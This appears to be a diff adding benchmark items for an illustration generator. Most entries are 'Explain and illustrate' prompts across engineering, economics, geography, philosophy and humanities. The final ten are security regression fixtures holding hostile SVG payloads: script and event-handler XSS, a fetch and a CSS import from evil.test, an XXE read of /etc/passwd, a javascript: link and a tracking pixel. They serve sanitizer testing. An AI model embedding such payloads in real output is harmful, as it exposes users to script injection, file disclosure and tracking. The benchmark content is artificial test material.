+      "prompt": "Explain and illustrate: Two-stroke engine cross-section"
+    },
+    {
+      "id": "bench_116",
+      "domain": "Engineering",
+      "title": "Fiber optic total internal reflection",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Fiber optic total internal reflection"
+    },
+    {
+      "id": "bench_117",
+      "domain": "Engineering",
+      "title": "Kalman filter predict-update cycle",
+      "category": "source_grounded",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Kalman filter predict-update cycle"
+    },
+    {
+      "id": "bench_118",
+      "domain": "Engineering",
+      "title": "Hydroelectric Pelton wheel nozzle",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Hydroelectric Pelton wheel nozzle"
+    },
+    {
+      "id": "bench_119",
+      "domain": "Engineering",
+      "title": "MOSFET I-V saturation curves",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: MOSFET I-V saturation curves"
+    },
+    {
+      "id": "bench_120",
+      "domain": "Engineering",
+      "title": "Solar PV MPPT inverter topology",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Solar PV MPPT inverter topology"
+    },
+    {
+      "id": "bench_121",
+      "domain": "Economics",
+      "title": "Supply and demand deadweight loss",
+      "category": "follow_up_edit",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Supply and demand deadweight loss"
+    },
+    {
+      "id": "bench_122",
+      "domain": "Economics",
+      "title": "IS-LM macroeconomic equilibrium shift",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: IS-LM macroeconomic equilibrium shift"
+    },
+    {
+      "id": "bench_123",
+      "domain": "Economics",
+      "title": "Phillips curve short vs long run",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Phillips curve short vs long run"
+    },
+    {
+      "id": "bench_124",
+      "domain": "Economics",
+      "title": "Prisoner dilemma payoff matrix",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Prisoner dilemma payoff matrix"
+    },
+    {
+      "id": "bench_125",
+      "domain": "Economics",
+      "title": "Lorenz curve Gini coefficient",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Lorenz curve Gini coefficient"
+    },
+    {
+      "id": "bench_126",
+      "domain": "Economics",
+      "title": "Monopolistic competition MR=MC",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Monopolistic competition MR=MC"
+    },
+    {
+      "id": "bench_127",
+      "domain": "Economics",
+      "title": "Compound interest vs linear growth",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Compound interest vs linear growth"
+    },
+    {
+      "id": "bench_128",
+      "domain": "Economics",
+      "title": "Yield curve normal vs inverted",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Yield curve normal vs inverted"
+    },
+    {
+      "id": "bench_129",
+      "domain": "Economics",
+      "title": "Laffer curve tax revenue",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Laffer curve tax revenue"
+    },
+    {
+      "id": "bench_130",
+      "domain": "Economics",
+      "title": "Comparative advantage PPF trade",
+      "category": "source_grounded",
+      "strategy": "interactive_widget",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Comparative advantage PPF trade"
+    },
+    {
+      "id": "bench_131",
+      "domain": "Economics",
+      "title": "Black-Scholes option payoff hockey stick",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Black-Scholes option payoff hockey stick"
+    },
+    {
+      "id": "bench_132",
+      "domain": "Economics",
+      "title": "Externalities Pigouvian tax wedge",
+      "category": "follow_up_edit",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Externalities Pigouvian tax wedge"
+    },
+    {
+      "id": "bench_133",
+      "domain": "Economics",
+      "title": "Liquidity trap zero lower bound",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Liquidity trap zero lower bound"
+    },
+    {
+      "id": "bench_134",
+      "domain": "Economics",
+      "title": "Indifference curve budget constraint",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Indifference curve budget constraint"
+    },
+    {
+      "id": "bench_135",
+      "domain": "Economics",
+      "title": "Solow growth steady state",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Solow growth steady state"
+    },
+    {
+      "id": "bench_136",
+      "domain": "Geography",
+      "title": "Subduction zone oceanic trench volcano",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Subduction zone oceanic trench volcano"
+    },
+    {
+      "id": "bench_137",
+      "domain": "Geography",
+      "title": "Rain shadow orographic precipitation",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Rain shadow orographic precipitation"
+    },
+    {
+      "id": "bench_138",
+      "domain": "Geography",
+      "title": "Hadley Ferrel Polar atmospheric cells",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Hadley Ferrel Polar atmospheric cells"
+    },
+    {
+      "id": "bench_139",
+      "domain": "Geography",
+      "title": "River meander oxbow lake formation",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: River meander oxbow lake formation"
+    },
+    {
+      "id": "bench_140",
+      "domain": "Geography",
+      "title": "Thermohaline ocean conveyor belt",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Thermohaline ocean conveyor belt"
+    },
+    {
+      "id": "bench_141",
+      "domain": "Geography",
+      "title": "Carbon cycle geological reservoirs",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Carbon cycle geological reservoirs"
+    },
+    {
+      "id": "bench_142",
+      "domain": "Geography",
+      "title": "El Nino vs La Nina Pacific Walker cell",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: El Nino vs La Nina Pacific Walker cell"
+    },
+    {
+      "id": "bench_143",
+      "domain": "Geography",
+      "title": "Glacial U-shaped valley moraines",
+      "category": "follow_up_edit",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Glacial U-shaped valley moraines"
+    },
+    {
+      "id": "bench_144",
+      "domain": "Geography",
+      "title": "Plate tectonic transform fault",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Plate tectonic transform fault"
+    },
+    {
+      "id": "bench_145",
+      "domain": "Geography",
+      "title": "Aquifer confined vs water table well",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Aquifer confined vs water table well"
+    },
+    {
+      "id": "bench_146",
+      "domain": "Geography",
+      "title": "Coral atoll Darwin subsidence stages",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Coral atoll Darwin subsidence stages"
+    },
+    {
+      "id": "bench_147",
+      "domain": "Geography",
+      "title": "Urban heat island temperature profile",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Urban heat island temperature profile"
+    },
+    {
+      "id": "bench_148",
+      "domain": "Geography",
+      "title": "Delta distributary sediment fan",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Delta distributary sediment fan"
+    },
+    {
+      "id": "bench_149",
+      "domain": "Geography",
+      "title": "Milankovitch orbital eccentricity",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Milankovitch orbital eccentricity"
+    },
+    {
+      "id": "bench_150",
+      "domain": "Geography",
+      "title": "Earth interior crust-mantle-core cross-section",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Earth interior crust-mantle-core cross-section"
+    },
+    {
+      "id": "bench_151",
+      "domain": "Philosophy",
+      "title": "Aristotelian square of opposition",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Aristotelian square of opposition"
+    },
+    {
+      "id": "bench_152",
+      "domain": "Philosophy",
+      "title": "Trolley problem utilitarian vs deontological",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Trolley problem utilitarian vs deontological"
+    },
+    {
+      "id": "bench_153",
+      "domain": "Philosophy",
+      "title": "Plato divided line epistemology",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Plato divided line epistemology"
+    },
+    {
+      "id": "bench_154",
+      "domain": "Philosophy",
+      "title": "Hegelian thesis-antithesis-synthesis",
+      "category": "follow_up_edit",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Hegelian thesis-antithesis-synthesis"
+    },
+    {
+      "id": "bench_155",
+      "domain": "Philosophy",
+      "title": "Rawls veil of ignorance decision grid",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Rawls veil of ignorance decision grid"
+    },
+    {
+      "id": "bench_156",
+      "domain": "Philosophy",
+      "title": "Modus ponens vs modus tollens tree",
+      "category": "source_grounded",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Modus ponens vs modus tollens tree"
+    },
+    {
+      "id": "bench_157",
+      "domain": "Philosophy",
+      "title": "Occam razor model complexity tradeoff",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Occam razor model complexity tradeoff"
+    },
+    {
+      "id": "bench_158",
+      "domain": "Philosophy",
+      "title": "Popper falsifiability demarcation",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Popper falsifiability demarcation"
+    },
+    {
+      "id": "bench_159",
+      "domain": "Philosophy",
+      "title": "Kant analytic-synthetic a priori matrix",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Kant analytic-synthetic a priori matrix"
+    },
+    {
+      "id": "bench_160",
+      "domain": "Philosophy",
+      "title": "Prisoners epistemic common knowledge",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Prisoners epistemic common knowledge"
+    },
+    {
+      "id": "bench_161",
+      "domain": "Philosophy",
+      "title": "Gettier justified true belief counterexample",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Gettier justified true belief counterexample"
+    },
+    {
+      "id": "bench_162",
+      "domain": "Philosophy",
+      "title": "Ship of Theseus identity timeline",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Ship of Theseus identity timeline"
+    },
+    {
+      "id": "bench_163",
+      "domain": "Philosophy",
+      "title": "Bayesian confirmation updating",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Bayesian confirmation updating"
+    },
+    {
+      "id": "bench_164",
+      "domain": "Philosophy",
+      "title": "Pascal wager decision matrix",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Pascal wager decision matrix"
+    },
+    {
+      "id": "bench_165",
+      "domain": "Philosophy",
+      "title": "Sorites paradox vagueness boundary",
+      "category": "follow_up_edit",
+      "strategy": "interactive_widget",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Sorites paradox vagueness boundary"
+    },
+    {
+      "id": "bench_166",
+      "domain": "Conceptual & Humanities",
+      "title": "Printing press spread across Europe timeline",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Printing press spread across Europe timeline"
+    },
+    {
+      "id": "bench_167",
+      "domain": "Conceptual & Humanities",
+      "title": "Indo-European language family tree",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Indo-European language family tree"
+    },
+    {
+      "id": "bench_168",
+      "domain": "Conceptual & Humanities",
+      "title": "Chomsky X-bar syntax parse tree",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Chomsky X-bar syntax parse tree"
+    },
+    {
+      "id": "bench_169",
+      "domain": "Conceptual & Humanities",
+      "title": "Sonata allegro musical form structure",
+      "category": "source_grounded",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Sonata allegro musical form structure"
+    },
+    {
+      "id": "bench_170",
+      "domain": "Conceptual & Humanities",
+      "title": "Hero journey narrative monomyth cycle",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Hero journey narrative monomyth cycle"
+    },
+    {
+      "id": "bench_171",
+      "domain": "Conceptual & Humanities",
+      "title": "Roman Republic checks and balances",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Roman Republic checks and balances"
+    },
+    {
+      "id": "bench_172",
+      "domain": "Conceptual & Humanities",
+      "title": "Silk Road overland-maritime trade nodes",
+      "category": "novel_concept",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Silk Road overland-maritime trade nodes"
+    },
+    {
+      "id": "bench_173",
+      "domain": "Conceptual & Humanities",
+      "title": "Design thinking double diamond process",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Design thinking double diamond process"
+    },
+    {
+      "id": "bench_174",
+      "domain": "Conceptual & Humanities",
+      "title": "Bloom taxonomy cognitive hierarchy",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Bloom taxonomy cognitive hierarchy"
+    },
+    {
+      "id": "bench_175",
+      "domain": "Conceptual & Humanities",
+      "title": "Spaced repetition FSRS memory stability",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Spaced repetition FSRS memory stability"
+    },
+    {
+      "id": "bench_176",
+      "domain": "Conceptual & Humanities",
+      "title": "Incremental reading extract-cloze workflow",
+      "category": "follow_up_edit",
+      "strategy": "hybrid_composed",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Incremental reading extract-cloze workflow"
+    },
+    {
+      "id": "bench_177",
+      "domain": "Conceptual & Humanities",
+      "title": "Agile sprint feedback loop",
+      "category": "novel_concept",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Agile sprint feedback loop"
+    },
+    {
+      "id": "bench_178",
+      "domain": "Conceptual & Humanities",
+      "title": "Three-act dramatic tension arc",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "moderate",
+      "prompt": "Explain and illustrate: Three-act dramatic tension arc"
+    },
+    {
+      "id": "bench_179",
+      "domain": "Conceptual & Humanities",
+      "title": "Phoneme IPA vowel quadrilateral",
+      "category": "novel_concept",
+      "strategy": "arbitrary_svg",
+      "complexity": "simple",
+      "prompt": "Explain and illustrate: Phoneme IPA vowel quadrilateral"
+    },
+    {
+      "id": "bench_180",
+      "domain": "Conceptual & Humanities",
+      "title": "Cognitive load intrinsic-extraneous-germane",
+      "category": "novel_concept",
+      "strategy": "interactive_widget",
+      "complexity": "complex",
+      "prompt": "Explain and illustrate: Cognitive load intrinsic-extraneous-germane"
+    },
+    {
+      "id": "bench_181",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 1",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #1"
+    },
+    {
+      "id": "bench_182",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 2",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #2"
+    },
+    {
+      "id": "bench_183",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 3",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #3"
+    },
+    {
+      "id": "bench_184",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 4",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #4"
+    },
+    {
+      "id": "bench_185",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 5",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #5"
+    },
+    {
+      "id": "bench_186",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 6",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #6"
+    },
+    {
+      "id": "bench_187",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 7",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #7"
+    },
+    {
+      "id": "bench_188",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 8",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #8"
+    },
+    {
+      "id": "bench_189",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 9",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #9"
+    },
+    {
+      "id": "bench_190",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 10",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #10"
+    },
+    {
+      "id": "bench_191",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 11",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #11"
+    },
+    {
+      "id": "bench_192",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 12",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #12"
+    },
+    {
+      "id": "bench_193",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 13",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #13"
+    },
+    {
+      "id": "bench_194",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 14",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #14"
+    },
+    {
+      "id": "bench_195",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 15",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #15"
+    },
+    {
+      "id": "bench_196",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 16",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #16"
+    },
+    {
+      "id": "bench_197",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 17",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #17"
+    },
+    {
+      "id": "bench_198",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 18",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #18"
+    },
+    {
+      "id": "bench_199",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 19",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #19"
+    },
+    {
+      "id": "bench_200",
+      "domain": "Multi-Panel Educational",
+      "title": "Multi-panel comparative figure 20",
+      "category": "multi_panel",
+      "strategy": "scene_graph",
+      "complexity": "complex",
+      "prompt": "Create a multi-panel educational comparison figure #20"
+    },
+    {
+      "id": "bench_sec_01",
+      "domain": "Security",
+      "title": "Adversarial SVG payload 1",
+      "category": "adversarial_security",
+      "strategy": "arbitrary_svg",
+      "complexity": "adversarial",
+      "prompt": "Adversarial security regression fixture",
+      "fixtureSvg": "<svg xmlns=\"http://www.w3.org/2000/svg\"><script>alert(1)</script><rect width=\"10\" height=\"10\"/></svg>"
+    },
+    {
+      "id": "bench_sec_02",
+      "domain": "Security",
+      "title": "Adversarial SVG payload 2",
+      "category": "adversarial_security",
+      "strategy": "arbitrary_svg",
+      "complexity": "adversarial",
+      "prompt": "Adversarial security regression fixture",
+      "fixtureSvg": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width=\"10\" height=\"10\" onload=\"fetch('https://evil.test')\"/></svg>"
+    },
+    {
+      "id": "bench_sec_03",
+      "domain": "Security",
+      "title": "Adversarial SVG payload 3",
+      "category": "adversarial_security",
+      "strategy": "arbitrary_svg",
+      "complexity": "adversarial",
+      "prompt": "Adversarial security regression fixture",
+      "fixtureSvg": "<svg xmlns=\"http://www.w3.org/2000/svg\"><foreignObject width=\"100\" height=\"100\"><body>xss</body></foreignObject></svg>"
+    },
+    {
+      "id": "bench_sec_04",
+      "domain": "Security",
+      "title": "Adversarial SVG payload 4",
+      "category": "adversarial_security",
+      "strategy": "arbitrary_svg",
+      "complexity": "adversarial",
+      "prompt": "Adversarial security regression fixture",
+      "fixtureSvg": "<!DOCTYPE svg [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><svg>&xxe;</svg>"
+    },
+    {
+      "id": "bench_sec_05",
+      "domain": "Security",
+      "title": "Adversarial SVG payload 5",
+      "category": "adversarial_security",
+      "strategy": "arbitrary_svg",
+      "complexity": "adversarial",
+      "prompt": "Adversarial security regression fixture",
+      "fixtureSvg": "<svg xmlns=\"http://www.w3.org/2000/svg\"><a href=\"javascript:alert(1)\"><rect width=\"20\" height=\"20\"/></a></svg>"
+    },
+    {
+      "id": "bench_sec_06",
+      "domain": "Security",
+      "title": "Adversarial SVG payload 6",
+      "category": "adversarial_security",
+      "strategy": "arbitrary_svg",
+      "complexity": "adversarial",
+      "prompt": "Adversarial security regression fixture",
+      "fixtureSvg": "<svg xmlns=\"http://www.w3.org/2000/svg\"><image href=\"https://tracker.evil/pixel.png\" width=\"1\" height=\"1\"/></svg>"
+    },
+    {
+      "id": "bench_sec_07",
+      "domain": "Security",
+      "title": "Adversarial SVG payload 7",
+      "category": "adversarial_security",
+      "strategy": "arbitrary_svg",
+      "complexity": "adversarial",
+      "prompt": "Adversarial security regression fixture",
+      "fixtureSvg": "<svg xmlns=\"http://www.w3.org/2000/svg\"><style>@import url(\"https://evil.test/s.css\");</style><rect width=\"10\" height=\"10\"/></svg>"
+    },
+    {
+      "id": "bench_sec_08",
+      "domain": "Security",
+      "title": "Adversarial SVG payload 8",
+      "category": "adversarial_security",
+      "strategy": "arbitrary_svg",
+      "complexity": "adversarial",
+      "prompt": "Adversarial security regression fixture",
+      "fixtureSvg": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width=\"NaN\" height=\"10\"/></svg>"
+    },
+    {
+      "id": "bench_sec_09",
+      "domain": "Security",
+      "title": "Adversarial SVG payload 9",
+      "category": "adversarial_security",
+      "strategy": "arbitrary_svg",
+      "complexity": "adversarial",
+      "prompt": "Adversarial security regression fixture",
+      "fixtureSvg": "<svg xmlns=\"http://www.w3.org/2000/svg\"><iframe src=\"https://evil.test\"/></svg>"
+    },
+    {
+      "id": "bench_sec_10",
+      "domain": "Security",
+      "title": "Adversarial SVG payload 10",
+      "category": "adversarial_security",
+      "strategy": "arbitrary_svg",
+      "complexity": "adversarial",
+      "prompt": "Adversarial security regression fixture",
+      "fixtureSvg": "<svg xmlns=\"http://www.w3.org/2000/svg\"><path d=\"M0 0\" onclick=\"alert(1)\"/></svg>"
+    }
+  ]
+}
